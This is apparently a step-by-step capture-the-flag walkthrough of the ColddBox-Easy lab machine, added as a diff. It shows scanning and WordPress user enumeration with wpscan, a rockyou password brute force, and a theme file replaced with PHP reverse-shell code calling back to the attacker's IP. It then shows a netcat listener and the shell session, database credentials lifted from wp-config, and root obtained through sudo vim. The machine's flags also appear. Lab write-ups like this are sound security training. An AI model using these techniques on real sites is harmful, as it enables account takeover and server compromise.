@@ -1,0 +1,227 @@
+step 1 setup machine
+step 2 get the ip address 
+
+sudo arp-scan --local
+
+192.168.1.26    08:00:27:17:6d:75       PCS Systemtechnik GmbH
+
+step3
+
+sudo nmap -sS 192.168.1.26
+
+
+PORT   STATE SERVICE
+80/tcp open  http
+
+step5 open the ip adress in web browser
+
+[!] 35 vulnerabilities identified:
+ |
+ | [!] Title: WordPress 3.7 to 5.7.1 - Object Injection in PHPMailer
+ |     Fixed in: 4.1.33
+ |     References:
+ |      - https://wpscan.com/vulnerability/4cd46653-4470-40ff-8aac-318bee2f998d
+ |      - https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2020-36326
+ |      - https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2018-19296
+ |      - https://github.com/WordPress/WordPress/commit/267061c9595fedd321582d14c21ec9e7da2dcf62
+ |      - https://wordpress.org/news/2021/05/wordpress-5-7-2-security-release/
+ |      - https://github.com/PHPMailer/PHPMailer/commit/e2e07a355ee8ff36aba21d0242c5950c56e4c6f9
+ |      - https://www.wordfence.com/blog/2021/05/wordpress-5-7-2-security-release-what-you-need-to-know/
+ |      - https://www.youtube.com/watch?v=HaW15aMzBUM
+
+[!] 1 vulnerability identified:
+ |
+ | [!] Title: Twenty Fifteen Theme <= 1.1 - DOM Cross-Site Scripting (XSS)
+ |     Fixed in: 1.2
+ |     References:
+ |      - https://wpscan.com/vulnerability/2499b30a-4bcc-462a-935e-1fe4664b95d5
+ |      - https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2015-3429
+ |      - https://blog.sucuri.net/2015/05/jetpack-and-twentyfifteen-vulnerable-to-dom-based-xss-millions-of-wordpress-websites-affected-millions-of-wordpress-websites-affected.html
+ |      - https://packetstormsecurity.com/files/131802/
+ |      - https://seclists.org/fulldisclosure/2015/May/41
+ |
+ | Version: 1.0 (80% confidence)
+ | Found By: Style (Passive Detection)
+ |  - http://192.168.1.26/wp-content/themes/twentyfifteen/style.css?ver=4.1.31, Match: 'Version: 1.0'
+
+[+] Enumerating All Plugins (via Passive Methods)
+
+
+
+
+step 6 trying to get all the users
+
+
+ wpscan --url http://192.168.1.26/ --enumerate u  
+
+
+[i] User(s) Identified:
+
+
+
+[+] the cold in person
+ | Found By: Rss Generator (Passive Detection)
+
+[+] c0ldd
+ | Found By: Author Id Brute Forcing - Author Pattern (Aggressive Detection)
+ | Confirmed By: Login Error Messages (Aggressive Detection)
+
+[+] hugo
+ | Found By: Author Id Brute Forcing - Author Pattern (Aggressive Detection)
+ | Confirmed By: Login Error Messages (Aggressive Detection)
+
+[+] philip
+ | Found By: Author Id Brute Forcing - Author Pattern (Aggressive Detection)
+ | Confirmed By: Login Error Messages (Aggressive Detection)
+
+
+step 7 bruteforcing the user password
+
+wpscan --url http://192.168.1.26/ --usernames username.txt --passwords /usr/share/wordlists/rockyou.txt
+
+[!] Valid Combinations Found:
+ | Username: c0ldd , Password: 9876543210
+
+[!] No WPScan API Token given, as a result vulnerability data has not been output.
+[!] You can get a free API token with 25 daily requests by registering at https://wpscan.com/register
+
+[+] Finished: Sun Feb 22 20:08:12 2026
+[+] Requests Done: 177
+[+] Cached Requests: 5
+[+] Data Sent: 44.132 KB
+[+] Data Received: 258.713 KB
+[+] Memory used: 297.605 MB
+[+] Elapsed time: 00:00:06
+
+step 8 i opened the admin panel and changeed the comments.php code to reverse shell code 
+
+
+set_time_limit (0);
+$VERSION = "1.0";
+$ip = '192.168.1.19';  // CHANGE THIS
+$port = 5555;       // CHANGE THIS
+$chunk_size = 1400;
+$write_a = null;
+$error_a = null;
+$shell = 'uname -a; w; id; /bin/sh -i';
+$daemon = 0;
+$debug = 0;
+
+step 9 i connected using nc -lvp 5555
+
+listening on [any] 5555 ...
+192.168.1.22: inverse host lookup failed: Host name lookup failure
+connect to [192.168.1.19] from (UNKNOWN) [192.168.1.22] 53300
+Linux ColddBox-Easy 4.4.0-186-generic #216-Ubuntu SMP Wed Jul 1 05:34:05 UTC 2020 x86_64 x86_64 x86_64 GNU/Linux
+ 15:45:43 up 11 min,  0 users,  load average: 0.00, 0.00, 0.00
+USER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+/bin/sh: 0: can't access tty; job control turned off
+$ ls  
+bin
+boot
+dev
+etc
+home
+initrd.img
+initrd.img.old
+lib
+lib64
+lost+found
+media
+mnt
+opt
+proc
+root
+run
+sbin
+snap
+srv
+sys
+tmp
+usr
+var
+vmlinuz
+vmlinuz.old
+$ sudo su
+sudo: no tty present and no askpass program specified
+
+inux ColddBox-Easy 4.4.0-186-generic #216-Ubuntu SMP Wed Jul 1 05:34:05 UTC 2020 x86_64 x86_64 x86_64 
+GNU/Linux
+ 15:45:43 up 11 min, 0 users, load average: 0.00, 0.00, 0.00 USER TTY FROM LOGIN@ IDLE JCPU PCPU WHAT 
+uid=33(www-data) gid=33(www-data) groups=33(www-data) /bin/sh: 0: can't access tty; job control turned off $ 
+ls bin boot dev etc home initrd.img initrd.img.old lib lib64 lost+found media mnt opt proc root run sbin 
+snap srv sys tmp usr var vmlinuz vmlinuz.old
+
+because it is showing that no tty present that means no terminal is present
+
+so i searched on internet and got the current shell is /bin/sh and we have to switch to bash shell 
+so by using python3 -c 'import pty pty.spawn("/bin/bash")'
+
+i got the coldbox terminal access 
+
+i tried to open the user.txt but it didnt opened so i searched fo rthe user i got www-data as the current user
+so now the next task is to become the c0ldd as user
+
+so i manually searched to get the user credentials but didnt get beacause it has lots of files
+
+as i m exploiting webapp so i need to find is file so i find the www file so i got html file inside that all the 
+files were available i searched some files and in config file i got the login credential of  c0ldd
+
+/ ** MySQL settings - You can get this info from your web host ** //
+/** The name of the database for WordPress */
+define('DB_NAME', 'colddbox');
+
+/** MySQL database username */
+define('DB_USER', 'c0ldd');
+
+/** MySQL database password */
+define('DB_PASSWORD', 'cybersecurity');
+
+/** MySQL hostname */
+define('DB_HOST', 'localhost');
+
+/** Database Charset to use in creating database tables. */
+define('DB_CHARSET', 'utf8');
+
+/** The Database Collate type. Don't change this if in doubt. */
+define('DB_COLLATE', '');
+
+
+step 10 changing the user
+
+to change the user i used su c0ldd
+and password cybersecurity
+
+now i tried to open the user.txt i m able to see what inside user.txt the flag in base64 encoded
+ctf step 1 = mVsaWNpZGFkZXMsIHByaW1lciBuaXZlbCBjb25zZWd1aWRvIQ==
+the meaning is first step completed
+
+
+next step is root user
+now when i tried to make this user a superuser to this gave me Disculpe, el usuario c0ldd no está autorizado para ejecutar «/bin/su» como root en ColddBox-Easy
+after this i searched to get the root user so i found sudo -l i run it and god something
+
+c0ldd@ColddBox-Easy:/$ sudo -l
+sudo -l                                                 
+[sudo] password for c0ldd: cybersecurity                
+                                                        
+Coincidiendo entradas por defecto para c0ldd en ColddBox-Easy:
+    env_reset, mail_badpass,                            
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+                                                        
+El usuario c0ldd puede ejecutar los siguientes comandos en ColddBox-Easy:
+    (root) /usr/bin/vim                                 
+    (root) /bin/chmod                                   
+    (root) /usr/bin/ftp 
+
+i choose the vim option i searched on internet how to get the root access using vim so i so i got sudo vim 
+:!bash
+by this i got the root access 
+
+and i changed the directory to root
+i opened root.txt and got this    wqFGZWxpY2lkYWRlcywgbcOhcXVpbmEgY29tcGxldGFkYSE= i decoded it with base64 and got
+¡Felicidades, máquina completada!
+i translated it 
+
+Congratulations, machine completed!
